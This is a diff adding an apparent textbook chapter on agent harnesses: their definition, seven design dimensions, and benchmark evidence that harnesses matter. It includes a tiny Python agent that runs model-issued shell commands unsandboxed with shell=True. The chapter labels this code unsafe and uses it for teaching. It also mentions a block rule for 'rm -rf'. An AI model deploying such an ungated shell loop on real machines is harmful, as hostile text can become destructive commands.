@@ -1,0 +1,675 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>0.1 What a Harness Is — Agent Harness Engineering</title>
+<meta name="description" content="Chapter 0.1 of the Agent Harness Engineering book: the definition of an agent harness, the seven completeness dimensions, the evidence that the harness moves performance as much as the model, and a deep reading of the orientation papers.">
+<link rel="stylesheet" href="assets/book.css">
+<script src="assets/book.js" defer></script>
+</head>
+<body>
+<div class="shell">
+
+<aside class="rail">
+  <a class="home" href="index.html"><span class="glyph">hx</span><span>Agent Harness Engineering</span></a>
+  <div class="rail-label">Chapter 0.1</div>
+  <nav id="toc">
+    <a href="#why"><span class="n">01</span><span>Why start here</span><i class="lv dot1"></i></a>
+    <a href="#definition"><span class="n">02</span><span>The definition</span><i class="lv dot1"></i></a>
+    <a href="#smallest"><span class="n">03</span><span>The smallest harness</span><i class="lv dot1"></i></a>
+    <a href="#distinctions"><span class="n">04</span><span>Three distinctions</span><i class="lv dot2"></i></a>
+    <a href="#dimensions"><span class="n">05</span><span>Seven dimensions</span><i class="lv dot2"></i></a>
+    <a href="#evidence"><span class="n">06</span><span>Why it matters: evidence</span><i class="lv dot2"></i></a>
+    <a href="#landscape"><span class="n">07</span><span>The industry landscape</span><i class="lv dot3"></i></a>
+    <a href="#formal"><span class="n">08</span><span>Formal views</span><i class="lv dot4"></i></a>
+    <a href="#counter"><span class="n">09</span><span>The counter-arguments</span><i class="lv dot4"></i></a>
+    <a href="#papers"><span class="n">10</span><span>Paper deep dives</span><i class="lv dot3"></i></a>
+    <a href="#lab"><span class="n">11</span><span>Lab 0.1</span><i class="lv dot2"></i></a>
+    <a href="#gate"><span class="n">12</span><span>Mastery gate</span><i class="lv dot3"></i></a>
+    <a href="#quiz"><span class="n">13</span><span>Check yourself</span><i class="lv dot2"></i></a>
+    <a href="#glossary"><span class="n">14</span><span>Glossary</span><i class="lv dot1"></i></a>
+    <a href="#sources"><span class="n">15</span><span>Source notes</span><i class="lv dot3"></i></a>
+  </nav>
+  <div class="pn">
+    <a href="index.html"><b>← Previous</b>Book contents</a>
+    <a href="0-2-anatomy-of-a-harness.html"><b>Next →</b>0.2 Anatomy of a Claude Code-type system</a>
+  </div>
+  <button class="theme-btn" type="button">Theme: auto</button>
+</aside>
+
+<main>
+<header class="chapter measure">
+  <div class="crumbs"><a href="index.html">Book</a> / Part 0 — Orientation / Phase 0</div>
+  <span class="badge">Chapter 0.1 · Week 1</span>
+  <h1>What a harness is</h1>
+  <p class="standfirst">An agent is not a model. It is a model inside a machine that decides what the model sees, what it may touch, what happens when it is wrong, and when it stops. That machine is the harness. This chapter defines it precisely, shows the evidence that it moves results as much as the model does, and gives you a vocabulary you will use for the rest of the course.</p>
+  <dl class="meta">
+    <div><dt>Phase</dt><dd>P0 · 1 week</dd></div>
+    <div><dt>Lab output</dt><dd>Harness taxonomy sheet</dd></div>
+    <div><dt>Prerequisites</dt><dd>None beyond curiosity</dd></div>
+    <div><dt>Reading time</dt><dd>~70 minutes</dd></div>
+  </dl>
+  <div class="ladder" aria-label="How this chapter deepens">
+    <div><b style="color:var(--l1)"><i class="dot1"></i>Foundations</b>Plain-language definition, a 30-line agent, analogies.</div>
+    <div><b style="color:var(--l2)"><i class="dot2"></i>Working knowledge</b>The distinctions, the seven dimensions, the evidence.</div>
+    <div><b style="color:var(--l3)"><i class="dot3"></i>Production depth</b>How eight real systems make different bets.</div>
+    <div><b style="color:var(--l4)"><i class="dot4"></i>Research frontier</b>Transition systems, control theory, variance decomposition.</div>
+  </div>
+</header>
+
+<!-- ============================================================ -->
+<section id="why" class="measure">
+  <h2><span class="hn">01</span>Why the course starts here <span class="lvl l1">Foundations</span></h2>
+  <p class="lede">When people first build with large language models, they think the interesting object is the model. They swap models, compare benchmark tables, and wait for the next release. Then they put a model in charge of a real task, such as fixing a bug in a repository, and discover that almost everything that goes wrong has nothing to do with the model's intelligence.</p>
+  <p>The model reads a file that was silently cut off halfway, and reasons about the half it saw as if it were the whole. It runs a command that hangs forever, and nothing kills it. It "fixes" a failing test by deleting the test. It forgets, after thirty steps, what it was asked to do. It is talked into running a destructive command by text hidden in a README. It declares victory while the build is still red.</p>
+  <p>None of these are model failures in the narrow sense. Each is a failure of the <em>system around the model</em>: the code that truncated the file without saying so, the missing timeout, the missing write-protection on tests, the context that was never re-anchored, the missing boundary between data and instructions, the missing check before "done." That surrounding system is the <strong>harness</strong>, and learning to engineer it is what this book is about.</p>
+  <div class="note key">
+    <span class="h">The thesis of the whole course</span>
+    <p>Model capability is something you <em>buy</em>. Harness quality is something you <em>engineer</em>. On long, multi-step tasks, the second can move outcomes by as much as the first, and it is the only one of the two you fully control.</p>
+  </div>
+</section>
+
+<!-- ============================================================ -->
+<section id="definition" class="measure">
+  <h2><span class="hn">02</span>The definition <span class="lvl l1">Foundations</span></h2>
+  <p>The definition that organizes everything in this book is deliberately blunt:</p>
+  <blockquote><p>The harness is everything in an agent system that is not the model weights.</p></blockquote>
+  <p>Put another way: if you are not the model, you are the harness. The system prompt is harness. The list of tools, their names and descriptions, is harness. The code that runs a shell command, captures its output, and decides how much of it to show the model is harness. So are the retry policy when the API is overloaded, the rule that blocks <code>rm -rf</code>, the summary written when the conversation gets too long, the log of every step, and the test run that decides whether the agent is allowed to say "done."</p>
+  <p>More formally, the harness is a <strong>mediator between a stochastic policy and an environment with side effects</strong>. The model is the <em>policy</em>: given some text, it produces a probability distribution over next tokens, and from those tokens we extract either an answer or a request to act. It is <em>stochastic</em> because sampling makes it non-deterministic. The <em>environment</em> is everything the agent can affect: a file system, a shell, the network, a database, a person. Environments have <em>side effects</em>: an action changes the world, and some changes cannot be undone.</p>
+  <p>The harness sits between the two and makes four kinds of decision, over and over:</p>
+  <div class="cards">
+    <div class="card"><div class="k">1 · Perception</div><h4>What the model sees</h4><p>Which instructions, files, tool results, and memories enter the context window, in what order, and in what form.</p></div>
+    <div class="card"><div class="k">2 · Action</div><h4>What the model can do</h4><p>Which tools exist, how they are described, which arguments are legal, and which calls are allowed to run.</p></div>
+    <div class="card"><div class="k">3 · Recovery</div><h4>What happens when it errs</h4><p>How errors are reported back, whether failures are retried, whether a mistake can be rolled back.</p></div>
+    <div class="card"><div class="k">4 · Termination</div><h4>When it stops</h4><p>Turn budgets, cost ceilings, success checks, loop detection, and the rules for asking a human.</p></div>
+  </div>
+
+  <figure>
+  <svg viewBox="0 0 720 330" role="img" aria-label="Diagram: the model weights sit at the centre. Around them is the harness, organised into a structural core of execution, tools, context and lifecycle, and a control plane of observability, verification and governance. Outside the harness is the environment. Observations flow from the environment through the harness into the model; actions flow out of the model through the harness into the environment.">
+    <defs>
+      <marker id="ar1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 1 L9 5 L0 9 z" fill="var(--ink-3)"/></marker>
+    </defs>
+    <rect x="6" y="6" width="708" height="318" rx="16" fill="none" stroke="var(--rule-2)" stroke-dasharray="5 5"/>
+    <text x="22" y="26" font-size="11" font-weight="700" fill="var(--ink-3)" class="m" letter-spacing="1.2">ENVIRONMENT · repo · shell · network · people</text>
+    <rect x="30" y="40" width="660" height="270" rx="14" fill="var(--surface-2)" stroke="var(--rule-2)"/>
+    <text x="46" y="61" font-size="11" font-weight="700" fill="var(--accent)" class="m" letter-spacing="1.2">HARNESS · everything that is not the weights</text>
+    <text x="674" y="61" font-size="10" font-weight="700" fill="var(--ink-3)" class="m" text-anchor="end">STRUCTURAL CORE</text>
+    <g font-size="13" text-anchor="middle">
+      <rect x="46" y="72" width="142" height="54" rx="8" fill="var(--surface)" stroke="var(--rule-2)"/>
+      <text x="117" y="95" font-weight="700" fill="var(--ink)">Execution</text><text x="117" y="113" font-size="11" fill="var(--ink-3)">sandbox · processes</text>
+      <rect x="208" y="72" width="142" height="54" rx="8" fill="var(--surface)" stroke="var(--rule-2)"/>
+      <text x="279" y="95" font-weight="700" fill="var(--ink)">Tools</text><text x="279" y="113" font-size="11" fill="var(--ink-3)">schemas · the ACI</text>
+      <rect x="370" y="72" width="142" height="54" rx="8" fill="var(--surface)" stroke="var(--rule-2)"/>
+      <text x="441" y="95" font-weight="700" fill="var(--ink)">Context</text><text x="441" y="113" font-size="11" fill="var(--ink-3)">assembly · memory</text>
+      <rect x="532" y="72" width="142" height="54" rx="8" fill="var(--surface)" stroke="var(--rule-2)"/>
+      <text x="603" y="95" font-weight="700" fill="var(--ink)">Lifecycle</text><text x="603" y="113" font-size="11" fill="var(--ink-3)">loop · stop · orchestration</text>
+      <rect x="290" y="146" width="140" height="64" rx="32" fill="var(--accent-soft)" stroke="var(--accent)" stroke-width="1.5"/>
+      <text x="360" y="174" font-weight="700" fill="var(--accent)">Model weights</text><text x="360" y="193" font-size="12" fill="var(--accent)">the policy πθ</text>
+      <rect x="46" y="232" width="196" height="54" rx="8" fill="var(--surface)" stroke="var(--rule-2)"/>
+      <text x="144" y="255" font-weight="700" fill="var(--ink)">Observability</text><text x="144" y="273" font-size="11" fill="var(--ink-3)">traces · cost · replay</text>
+      <rect x="262" y="232" width="196" height="54" rx="8" fill="var(--surface)" stroke="var(--rule-2)"/>
+      <text x="360" y="255" font-weight="700" fill="var(--ink)">Verification</text><text x="360" y="273" font-size="11" fill="var(--ink-3)">tests · evaluators · gates</text>
+      <rect x="478" y="232" width="196" height="54" rx="8" fill="var(--surface)" stroke="var(--rule-2)"/>
+      <text x="576" y="255" font-weight="700" fill="var(--ink)">Governance</text><text x="576" y="273" font-size="11" fill="var(--ink-3)">policy · approvals · audit</text>
+    </g>
+    <text x="674" y="302" font-size="10" font-weight="700" fill="var(--ink-3)" class="m" text-anchor="end">CONTROL PLANE</text>
+    <line x1="12" y1="168" x2="286" y2="168" stroke="var(--ink-3)" stroke-width="1.4" marker-end="url(#ar1)"/>
+    <text x="48" y="160" font-size="11.5" fill="var(--ink-2)">observations → curated context</text>
+    <line x1="434" y1="190" x2="708" y2="190" stroke="var(--ink-3)" stroke-width="1.4" marker-end="url(#ar1)"/>
+    <text x="452" y="182" font-size="11.5" fill="var(--ink-2)">proposed actions → gated calls</text>
+  </svg>
+  <figcaption><b>Figure 1.</b> The model never touches the world directly. Everything it perceives has been selected by the harness, and everything it does passes back out through the harness. The seven boxes are the "completeness dimensions" used throughout the course (Section 05). The split into a structural core and a control plane follows the ETCLOVG survey.</figcaption>
+  </figure>
+
+  <div class="note analogy">
+    <span class="h">Three analogies, each useful for a different reason</span>
+    <ul>
+      <li><strong>The literal harness.</strong> A horse's harness is how a strong but undirected animal's power becomes useful work: the collar spreads load, the reins steer, the traces connect to the cart. Nobody thinks the harness is the horse, and nobody ploughs a field without one.</li>
+      <li><strong>Engine and chassis.</strong> The model is the engine; the harness is the chassis, steering, brakes, and dashboard. A faster engine in a car with no brakes is not a better car.</li>
+      <li><strong>CPU and operating system.</strong> The model is a CPU: it executes whatever it is fed. The harness is the operating system: it schedules work, manages memory, mediates I/O, enforces permissions, and keeps logs. This one is the most useful for engineers, because nearly every harness problem has an OS-shaped cousin: paging (context), syscalls (tools), sandboxing, permissions, and audit logs.</li>
+    </ul>
+  </div>
+</section>
+
+<!-- ============================================================ -->
+<section id="smallest" class="measure">
+  <h2><span class="hn">03</span>The smallest harness you can write <span class="lvl l1">Foundations</span></h2>
+  <p>The fastest way to see that the harness is real code with real decisions is to write one. The following is a complete agent in about thirty lines of Python. It uses one tool (a shell) and a model API that supports tool calls. Read it once for what it does, then a second time asking, at every line, <em>is this the model or the harness?</em></p>
+  <div class="file"><span class="path">tiny_agent.py</span><span class="tag">illustrative · not safe to run on a real machine</span></div>
+<pre><code><span class="t-k">import</span> subprocess
+<span class="t-k">from</span> anthropic <span class="t-k">import</span> Anthropic
+
+client = Anthropic()
+MODEL = <span class="t-s">"claude-sonnet-5-5"</span>                     <span class="t-c"># any tool-capable model works</span>
+SYSTEM = <span class="t-s">"You are a coding agent. Use the bash tool to inspect and change files. Stop when done."</span>
+TOOLS = [{
+    <span class="t-s">"name"</span>: <span class="t-s">"bash"</span>,
+    <span class="t-s">"description"</span>: <span class="t-s">"Run a shell command in the project directory; returns stdout and stderr."</span>,
+    <span class="t-s">"input_schema"</span>: {<span class="t-s">"type"</span>: <span class="t-s">"object"</span>,
+                     <span class="t-s">"properties"</span>: {<span class="t-s">"command"</span>: {<span class="t-s">"type"</span>: <span class="t-s">"string"</span>}},
+                     <span class="t-s">"required"</span>: [<span class="t-s">"command"</span>]},
+}]
+
+<span class="t-k">def</span> run_bash(command: str) -&gt; str:
+    p = subprocess.run(command, shell=<span class="t-k">True</span>, capture_output=<span class="t-k">True</span>, text=<span class="t-k">True</span>, timeout=<span class="t-n">60</span>)
+    out = (p.stdout + p.stderr)[-<span class="t-n">10_000</span>:]           <span class="t-c"># a truncation policy (tail only)</span>
+    <span class="t-k">return</span> out <span class="t-k">or</span> <span class="t-s">f"(no output, exit code {p.returncode})"</span>
+
+<span class="t-k">def</span> agent(task: str, max_turns: int = <span class="t-n">30</span>) -&gt; str:
+    messages = [{<span class="t-s">"role"</span>: <span class="t-s">"user"</span>, <span class="t-s">"content"</span>: task}]
+    <span class="t-k">for</span> _ <span class="t-k">in</span> range(max_turns):                          <span class="t-c"># stop condition: turn budget</span>
+        resp = client.messages.create(model=MODEL, max_tokens=<span class="t-n">4096</span>,
+                                      system=SYSTEM, tools=TOOLS, messages=messages)
+        messages.append({<span class="t-s">"role"</span>: <span class="t-s">"assistant"</span>, <span class="t-s">"content"</span>: resp.content})
+        <span class="t-k">if</span> resp.stop_reason != <span class="t-s">"tool_use"</span>:                <span class="t-c"># stop condition: model ended its turn</span>
+            <span class="t-k">return</span> <span class="t-s">""</span>.join(b.text <span class="t-k">for</span> b <span class="t-k">in</span> resp.content <span class="t-k">if</span> b.type == <span class="t-s">"text"</span>)
+        results = []
+        <span class="t-k">for</span> block <span class="t-k">in</span> resp.content:
+            <span class="t-k">if</span> block.type == <span class="t-s">"tool_use"</span>:
+                output = run_bash(block.input[<span class="t-s">"command"</span>])    <span class="t-c"># no policy gate, no sandbox</span>
+                results.append({<span class="t-s">"type"</span>: <span class="t-s">"tool_result"</span>, <span class="t-s">"tool_use_id"</span>: block.id, <span class="t-s">"content"</span>: output})
+        messages.append({<span class="t-s">"role"</span>: <span class="t-s">"user"</span>, <span class="t-s">"content"</span>: results})
+    <span class="t-k">return</span> <span class="t-s">"Stopped: turn budget exhausted."</span></code></pre>
+  <p>Exactly one expression in that file involves the model: <code>client.messages.create(...)</code>. Even that call's arguments are harness decisions: the system prompt, the tool schema, the token limit, and the message list are all chosen by your code. Everything else is harness, and every line hides a design decision you will spend a chapter on:</p>
+  <div class="tw"><table>
+    <thead><tr><th>Line</th><th>Hidden decision</th><th>What goes wrong if you get it wrong</th><th>Chapter</th></tr></thead>
+    <tbody>
+      <tr><td class="mono">for _ in range(max_turns)</td><td>What ends the loop</td><td>Runaway spend, or premature "done"</td><td class="mono">1.1</td></tr>
+      <tr><td class="mono">messages.append(...)</td><td>Context only ever grows</td><td>The window overflows; early instructions get lost in the middle</td><td class="mono">1.3, 1.4</td></tr>
+      <tr><td class="mono">TOOLS = [bash]</td><td>One maximally general tool</td><td>Hard to observe, hard to gate, easy to misuse</td><td class="mono">1.5</td></tr>
+      <tr><td class="mono">[-10_000:]</td><td>Truncate silently, keep the tail</td><td>The model reasons over a partial file as if it were complete</td><td class="mono">1.5</td></tr>
+      <tr><td class="mono">shell=True, timeout=60</td><td>Runs on the host with your privileges</td><td>A hostile string in a file becomes a command on your laptop</td><td class="mono">1.6, 1.7</td></tr>
+      <tr><td class="mono">(no logging at all)</td><td>Nothing is recorded</td><td>You cannot debug, replay, evaluate, or improve anything</td><td class="mono">1.8</td></tr>
+      <tr><td class="mono">SYSTEM = "...Stop when done."</td><td>"Done" is self-declared</td><td>The model declares success while tests fail</td><td class="mono">2.1, 3.5</td></tr>
+    </tbody>
+  </table></div>
+  <p>This tiny agent will genuinely fix simple bugs with a strong model. That is the trap. It works well enough to demo and badly enough to be dangerous, and the gap between the two is the subject of this book. You will build a version of it on day one of Phase 1 and spend the next nine months making every one of those hidden decisions explicit, measured, and safe.</p>
+  <div class="note">
+    <span class="h">Minimal is a legitimate design, not just a starting point</span>
+    <p>The SWE-agent team's <code>mini-swe-agent</code> is roughly a hundred lines of Python whose only tool is bash. It does not even use the provider's tool-calling interface, and its maintainers report scores above 70% on SWE-bench Verified with frontier models. Minimalism is a coherent bet: fewer moving parts, a linear and fully inspectable history, and less to go wrong. What it gives up is observability, gating, and safety. Those are exactly the things production harnesses add back.</p>
+  </div>
+</section>
+
+<!-- ============================================================ -->
+<section id="distinctions" class="measure">
+  <h2><span class="hn">04</span>Three distinctions you must be able to defend <span class="lvl l2">Working knowledge</span></h2>
+  <p>"Harness" sits close to three other words that people use loosely. Getting these boundaries right is not pedantry. Each confusion leads to a specific engineering mistake.</p>
+
+  <h3>Harness vs. framework</h3>
+  <p>A <strong>framework</strong> (LangChain, LlamaIndex, LangGraph, the OpenAI Agents SDK, Pydantic AI) is a <em>library you compose</em>. It gives you abstractions such as chains, retrievers, graph nodes, and tool decorators, and leaves it to you to assemble them into something that runs. A <strong>harness</strong> is a <em>running system</em>: it has a loop that is executing, a gate that is deciding, state that persists, and logs that are being written. You can build a harness with a framework, just as you can build a web server with a web framework. But a framework sitting in <code>requirements.txt</code> has no stop condition, no permission policy, and no trace.</p>
+  <p>The Meng et al. survey makes this precise with its completeness matrix: frameworks typically implement the execution loop and tool registry fully or partially, while leaving context management, state, lifecycle hooks, and evaluation partial or absent. In the survey's phrase, frameworks solve the <em>what</em> of agent architecture but not the <em>how</em> of reliable execution.</p>
+  <p><strong>The mistake this prevents:</strong> believing that because you adopted a framework, you have made the decisions a harness requires. You have not. You have deferred them, and the framework's defaults have made them for you, often invisibly.</p>
+
+  <h3>Harness vs. agent</h3>
+  <p>An <strong>agent</strong> is the deployed pair: <code>agent = (model, harness)</code>. Harness-Bench writes it as <em>Agent = Model + Harness</em>. This matters most when reading leaderboards. If one row is "Model A in Harness X" and another is "Model B in Harness Y," the difference between them is uninterpretable. You cannot tell how much came from A versus B and how much from X versus Y. This is the central complaint of <a href="#p-stop">Stop Comparing LLM Agents Without Disclosing the Harness</a>, which shows that on long-horizon tasks, changing the harness often moves scores more than changing the model.</p>
+  <p><strong>The mistake this prevents:</strong> choosing a model from a leaderboard, putting it in your own harness, and being surprised that it does not reproduce. The number you read was a property of somebody else's pair.</p>
+
+  <h3>Harness vs. prompt</h3>
+  <p>The <strong>system prompt</strong> is one component of the harness, and not usually the most important one. The harness also includes tool schemas and descriptions, middleware that rewrites or validates messages, memory files, retry policy, truncation rules, compaction strategy, permission rules, and verification gates. Several lines of evidence suggest that the non-prose parts carry more of the weight. AHE's ablations attribute its gains mostly to tools, middleware, and long-term memory, not to the system prompt. Self-Harness finds that generic instructions ("be careful") lose to concrete, executable harness changes.</p>
+  <p><strong>The mistake this prevents:</strong> treating "prompt engineering" as the whole discipline. This is the most common beginner error. People rewrite paragraphs of instructions to fix a problem that a ten-line validation check would fix permanently.</p>
+
+  <div class="note">
+    <span class="h">A useful nesting, from the ETCLOVG survey</span>
+    <p>The <em>Agent Harness Engineering</em> survey describes three expanding scopes: <strong>prompt engineering</strong> (crafting one input) ⊂ <strong>context engineering</strong> (curating everything that enters the window across many turns) ⊂ <strong>harness engineering</strong> (designing the whole runtime: execution, tools, context, lifecycle, observability, verification, and governance). Each scope includes the narrower ones. This course lives in the outermost circle.</p>
+  </div>
+</section>
+
+<!-- ============================================================ -->
+<section id="dimensions" class="measure">
+  <h2><span class="hn">05</span>The seven completeness dimensions <span class="lvl l2">Working knowledge</span></h2>
+  <p>To compare harnesses you need a checklist. This course uses seven dimensions, which you will use to classify every system you meet. They follow the ETCLOVG taxonomy from the <em>Agent Harness Engineering</em> survey (Li, Xiao, Zhang, Liu et al., 2026). The first four form the <strong>structural core</strong>: what the agent is made of. The last three form the <strong>control plane</strong>: how you watch it, check it, and constrain it.</p>
+  <div class="tw"><table>
+    <thead><tr><th>Dimension</th><th>The question it answers</th><th>Typical mechanisms</th><th>Failure if missing</th></tr></thead>
+    <tbody>
+      <tr><td><b>E · Execution</b></td><td>Where does the agent's code run, and with what limits?</td><td>Process groups, containers, microVMs, OS sandboxes (Seatbelt, Landlock), timeouts</td><td>Host compromise, fork bombs, irreproducible runs</td></tr>
+      <tr><td><b>T · Tools</b></td><td>How are capabilities described, discovered, and invoked?</td><td>Tool schemas, MCP, output truncation, error contracts</td><td>Tool misuse, selection thrash, dead-end errors</td></tr>
+      <tr><td><b>C · Context</b></td><td>What can the model see now, in this session, and across sessions?</td><td>Prompt assembly, memory files, retrieval, compaction</td><td>Context blowout, forgotten goals, repeated mistakes</td></tr>
+      <tr><td><b>L · Lifecycle</b></td><td>How does control flow, from one loop to many agents?</td><td>Turn loop, stop conditions, subagents, task queues</td><td>Execution runaway, premature stop, deadlock</td></tr>
+      <tr><td><b>O · Observability</b></td><td>What happened, what did it cost, and can we replay it?</td><td>Structured traces, token and cost telemetry, replay</td><td>Undebuggable failures, no basis for improvement</td></tr>
+      <tr><td><b>V · Verification</b></td><td>Did it actually work, and how do we know?</td><td>Tests, evaluator agents, benchmark hooks, regression suites</td><td>False completion, reward hacking, silent regressions</td></tr>
+      <tr><td><b>G · Governance</b></td><td>What is it allowed to do, and who approved it?</td><td>Permission rules, approval tiers, hooks, audit logs</td><td>Unsafe side effects, prompt-injection damage</td></tr>
+    </tbody>
+  </table></div>
+  <p>A second, closely related lens comes from the Meng et al. survey, which defines a harness as a six-tuple <strong>H = (E, T, C, S, L, V)</strong>: <em>Execution loop, Tool registry, Context manager, State store, Lifecycle hooks, Evaluation interface</em>. The two schemes overlap heavily but cut the cake differently. ETCLOVG puts the sandbox under E and the loop under L. Meng et al. put the loop under E, give persistent <em>state</em> its own letter, and fold governance into lifecycle hooks. You should be able to translate between them:</p>
+  <div class="tw"><table>
+    <thead><tr><th>Concern</th><th>ETCLOVG (this course)</th><th>ETCSLV (Meng et al.)</th></tr></thead>
+    <tbody>
+      <tr><td>Sandbox, processes, resource limits</td><td>E · Execution</td><td>outside the tuple (security model column)</td></tr>
+      <tr><td>The turn loop and stop conditions</td><td>L · Lifecycle</td><td>E · Execution loop</td></tr>
+      <tr><td>Tool catalogue, routing, validation</td><td>T · Tools</td><td>T · Tool registry</td></tr>
+      <tr><td>What enters the window</td><td>C · Context</td><td>C · Context manager</td></tr>
+      <tr><td>Progress and memory that survive</td><td>C · Context (memory)</td><td>S · State store</td></tr>
+      <tr><td>Interception: auth, policy, audit</td><td>G · Governance</td><td>L · Lifecycle hooks</td></tr>
+      <tr><td>Traces, cost, replay</td><td>O · Observability</td><td>V · Evaluation interface (partly)</td></tr>
+      <tr><td>Did it succeed?</td><td>V · Verification</td><td>V · Evaluation interface</td></tr>
+    </tbody>
+  </table></div>
+  <p>The Meng et al. survey also gives each component a characteristic failure mode, which is the most practical way to remember them. Execution runaway is an E failure. Tool misuse is a T failure. Context blowout is a C failure. State lost on a crash is an S failure. Unmonitored side effects are an L failure. Behavior nobody can observe is a V failure. Every failure you will debug in this course belongs to one of these columns. Learning to name the column quickly is half of diagnosis.</p>
+</section>
+
+<!-- ============================================================ -->
+<section id="evidence" class="measure">
+  <h2><span class="hn">06</span>Why it matters: the evidence <span class="lvl l2">Working knowledge</span></h2>
+  <p>"The harness matters" is easy to say. The interesting question is <em>how much</em>, compared with the model. Several independent lines of evidence, gathered in 2025 and 2026, now point the same way.</p>
+
+  <h3>A controlled experiment: harness variance vs. model variance</h3>
+  <p>The cleanest evidence comes from a factorial experiment in <a href="#p-stop">Stop Comparing LLM Agents Without Disclosing the Harness</a> (Zhang et al., 2026). The authors took three frontier models that sat close together on a public coding leaderboard (GLM-5.1, GPT-5.4, Kimi K2.6). They ran each model under three harness configurations on a difficulty-stratified 100-task subset of SWE-bench Verified, with the environment, task order, 50-step budget, and evaluation pipeline held fixed:</p>
+  <ul>
+    <li><strong>H1 (Minimal):</strong> no context compression, a verbose tool schema, no retries, no verification, no anomaly recovery.</li>
+    <li><strong>H2 (Improved):</strong> retrieval-based context compression, a minimal tool schema, and structured retry with exponential backoff.</li>
+    <li><strong>H3 (Full):</strong> H2 plus per-step self-checking, periodic drift checks, middleware that detects repeated action loops and contradictions, full output validation, and checkpoint rollback.</li>
+  </ul>
+  <figure>
+  <svg viewBox="0 0 640 300" role="img" aria-label="Slope chart of pass@1 on a 100-task SWE-bench Verified subset. GLM-5.1 rises from 52.5 percent under the minimal harness to 56.5 under the improved harness and 65.5 under the full harness. GPT-5.4 rises from 55.0 to 58.5 to 63.5. Kimi K2.6 rises from 52.0 to 59.0 to 60.5. The spread between harnesses is far larger than the spread between models at any one harness.">
+    <g class="m" font-size="10.5" fill="var(--ink-3)">
+      <line x1="90" y1="250" x2="530" y2="250" stroke="var(--rule-2)"/><text x="80" y="254" text-anchor="end">45%</text>
+      <line x1="90" y1="208" x2="530" y2="208" stroke="var(--rule)"/><text x="80" y="212" text-anchor="end">50%</text>
+      <line x1="90" y1="166" x2="530" y2="166" stroke="var(--rule)"/><text x="80" y="170" text-anchor="end">55%</text>
+      <line x1="90" y1="124" x2="530" y2="124" stroke="var(--rule)"/><text x="80" y="128" text-anchor="end">60%</text>
+      <line x1="90" y1="82" x2="530" y2="82" stroke="var(--rule)"/><text x="80" y="86" text-anchor="end">65%</text>
+      <line x1="90" y1="40" x2="530" y2="40" stroke="var(--rule)"/><text x="80" y="44" text-anchor="end">70%</text>
+      <text x="120" y="274" text-anchor="middle" font-weight="700" fill="var(--ink-2)">H1 Minimal</text>
+      <text x="300" y="274" text-anchor="middle" font-weight="700" fill="var(--ink-2)">H2 Improved</text>
+      <text x="480" y="274" text-anchor="middle" font-weight="700" fill="var(--ink-2)">H3 Full</text>
+      <text x="90" y="292" font-size="10" fill="var(--ink-3)">pass@1 · y-axis starts at 45%</text>
+    </g>
+    <polyline points="120,187 300,153.4 480,77.8" fill="none" stroke="var(--accent)" stroke-width="2.5"/>
+    <polyline points="120,166 300,136.6 480,94.6" fill="none" stroke="var(--warn)" stroke-width="2.5"/>
+    <polyline points="120,191.2 300,132.4 480,119.8" fill="none" stroke="var(--violet)" stroke-width="2.5"/>
+    <g>
+      <circle cx="120" cy="187" r="4.5" fill="var(--accent)"/><circle cx="300" cy="153.4" r="4.5" fill="var(--accent)"/><circle cx="480" cy="77.8" r="4.5" fill="var(--accent)"/>
+      <circle cx="120" cy="166" r="4.5" fill="var(--warn)"/><circle cx="300" cy="136.6" r="4.5" fill="var(--warn)"/><circle cx="480" cy="94.6" r="4.5" fill="var(--warn)"/>
+      <circle cx="120" cy="191.2" r="4.5" fill="var(--violet)"/><circle cx="300" cy="132.4" r="4.5" fill="var(--violet)"/><circle cx="480" cy="119.8" r="4.5" fill="var(--violet)"/>
+    </g>
+    <g font-size="12" font-weight="700">
+      <text x="492" y="81" fill="var(--accent)">GLM-5.1 65.5</text>
+      <text x="492" y="99" fill="var(--warn)">GPT-5.4 63.5</text>
+      <text x="492" y="124" fill="var(--violet)">Kimi K2.6 60.5</text>
+    </g>
+  </svg>
+  <figcaption><b>Figure 2.</b> Data from Zhang et al. (2026), Table 2. Each line is one model; the x-axis changes only the harness. Changing the harness moves a single model by 8.5–13.0 points. Changing the model at a fixed harness moves the score by only 2.5–5.0 points. The lines also cross: the "best model" depends on which harness you test it in.</figcaption>
+  </figure>
+  <p>The authors summarize the grid with a <strong>variance decomposition</strong>. Average harness-induced variance (HV) was 18.48 pp² and average model-induced variance (MV) was 2.37 pp², a ratio of <strong>7.8×</strong>. In <strong>6 of 9</strong> model-pair/harness-pair comparisons, the ranking of two models reversed when the harness changed. The paper is careful not to claim 7.8× is universal. The claim is narrower and more useful: <em>under controlled conditions, harness variance can dominate model variance, and you cannot know without measuring.</em></p>
+
+  <h3>Observational evidence from the field</h3>
+  <div class="tw"><table>
+    <thead><tr><th>Observation</th><th>Fixed</th><th>Changed</th><th>Effect</th><th>Strength of evidence</th></tr></thead>
+    <tbody>
+      <tr><td>AHE automatic harness evolution</td><td>Base model</td><td>Harness components, over 10 iterations</td><td>Terminal-Bench 2 pass@1 69.7% → 77.0%</td><td><span class="pill p">peer-style paper</span></td></tr>
+      <tr><td>SWE-bench Pro, Claude Opus 4.5</td><td>Model</td><td>SEAL standard scaffold vs. Claude Code</td><td>45.9% vs. 55.4%</td><td><span class="pill m">public leaderboard, cited by Zhang et al.</span></td></tr>
+      <tr><td>LangChain DeepAgents</td><td>Model</td><td>Self-verification prompts, middleware, hooks</td><td>Terminal-Bench 2.0: 52.8% → 66.5%</td><td><span class="pill w">vendor report, cited by Meng et al.</span></td></tr>
+      <tr><td>Epoch AI scaffold monitoring</td><td>Model</td><td>Scaffold only</td><td>Up to 11 pts (GPT-5) and 15 pts (Kimi K2 Thinking) on SWE-bench Verified</td><td><span class="pill m">third-party monitoring</span></td></tr>
+      <tr><td>An edit-format change for Grok Code Fast 1</td><td>Model</td><td>The edit tool's input format</td><td>6.7% → 68.3% on a coding benchmark</td><td><span class="pill w">practitioner report, cited by Meng et al.</span></td></tr>
+      <tr><td>Harness-Bench</td><td>Task suite, model pool</td><td>Six harnesses × eight models</td><td>23.8-point gap in the aggregate score between best and worst harness</td><td><span class="pill p">benchmark paper</span></td></tr>
+    </tbody>
+  </table></div>
+  <p>Treat the rows differently. AHE and Harness-Bench are research artifacts with stated protocols. Leaderboard comparisons are observational: the two scaffolds differ in many ways at once. Vendor and practitioner reports are informative but unaudited. The pattern is consistent across all of them, though, and that consistency is the real evidence.</p>
+
